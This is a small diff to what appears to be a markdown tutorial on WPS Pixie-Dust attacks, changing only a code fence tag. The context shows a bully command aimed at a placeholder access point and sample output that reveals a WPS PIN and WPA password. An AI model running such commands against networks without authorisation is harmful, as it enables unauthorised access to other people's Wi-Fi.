@@ -55,7 +55,7 @@ sudo bully -b AA:BB:CC:DD:EE:FF -d -v 3 wlan0mon
 
 When successful:
 
-```
+```text
 [Pixie-Dust] WPS PIN: 12345670
 [Pixie-Dust] WPA PSK: ActualPasswordHere
 [Pixie-Dust] AP SSID: HomeWiFi
